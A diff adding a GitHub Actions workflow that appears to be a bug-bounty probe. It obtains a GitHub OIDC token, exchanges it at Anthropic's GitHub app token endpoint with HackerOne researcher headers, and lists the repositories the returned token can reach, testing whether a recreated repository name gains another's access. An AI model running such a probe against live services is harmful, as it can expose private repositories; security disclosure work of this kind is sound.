@@ -1,0 +1,51 @@
+name: oidc-name-binding-recreated
+
+on:
+  workflow_dispatch:
+
+permissions:
+  id-token: write
+  contents: read
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Exchange and identify token repository
+        env:
+          H1_HANDLE: liamconner10
+        run: |
+          OIDC_URL="${ACTIONS_ID_TOKEN_REQUEST_URL}&audience=claude-code-github-action"
+          OIDC=$(curl -fsS \
+            -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" \
+            "$OIDC_URL" | jq -r .value)
+          echo "::add-mask::$OIDC"
+
+          PAYLOAD=$(printf '%s' "$OIDC" | cut -d. -f2)
+          PADLEN=$(( (4 - ${#PAYLOAD} % 4) % 4 ))
+          if [ "$PADLEN" -gt 0 ]; then
+            PAYLOAD="${PAYLOAD}$(printf '=%.0s' $(seq 1 "$PADLEN"))"
+          fi
+          printf '%s' "$PAYLOAD" | tr -- '-_' '+/' | base64 -d 2>/dev/null |
+            jq '{repository,repository_id,workflow_ref,workflow_sha}'
+
+          STATUS=$(curl -sS -o /tmp/exchange.json -w '%{http_code}' \
+            -X POST 'https://api.anthropic.com/api/github/github-app-token-exchange' \
+            -H "Authorization: Bearer $OIDC" \
+            -H 'Content-Type: application/json' \
+            -H "X-HackerOne-Handle: $H1_HANDLE" \
+            -H "X-HackerOne-Researcher: $H1_HANDLE" \
+            -d '{"permissions":{"contents":"read"}}')
+          echo "exchange_status=$STATUS"
+
+          APP_TOKEN=$(jq -r '.token // .app_token // empty' /tmp/exchange.json)
+          if [ -n "$APP_TOKEN" ]; then
+            echo "::add-mask::$APP_TOKEN"
+            curl -fsS \
+              -H "Authorization: Bearer $APP_TOKEN" \
+              -H 'Accept: application/vnd.github+json' \
+              'https://api.github.com/installation/repositories?per_page=20' |
+              jq '{total_count,repositories:[.repositories[]|{id,full_name}]}'
+          else
+            jq '{type,error,request_id}' /tmp/exchange.json
+          fi
